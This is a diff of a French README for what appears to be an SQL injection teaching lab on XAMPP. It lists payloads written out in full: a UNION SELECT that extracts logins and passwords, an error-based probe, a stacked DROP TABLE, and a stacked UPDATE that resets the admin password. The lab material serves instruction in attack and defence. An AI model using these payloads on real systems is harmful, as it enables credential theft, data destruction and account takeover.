@@ -71,7 +71,7 @@ Détail et payloads exacts sur la page `techniques.php`. En bref :
 4. **UNION** — `id = 0 UNION SELECT id, login, password, 1 FROM users`.
 5. **INTO OUTFILE** — via phpMyAdmin ; sur la config XAMPP par défaut
    (`secure_file_priv` vide) l'export **réussit** (voir la note ci-dessous).
-6. **information_schema** — dump du schéma (tables/colonnes) via phpMyAdmin.
+6. **information_schema** — dump du schéma (tables/colonnes) via UNION dans `compte.php`.
 7. **Error-based** — `id = 1'` → erreur `#1064` révélatrice.
 8. **DROP** (empilée) — login `bob'; DROP TABLE account; -- `.
 9. **UPDATE mot de passe** (empilée) — login `bob'; UPDATE users SET password='1234' WHERE login='admin'; -- `.
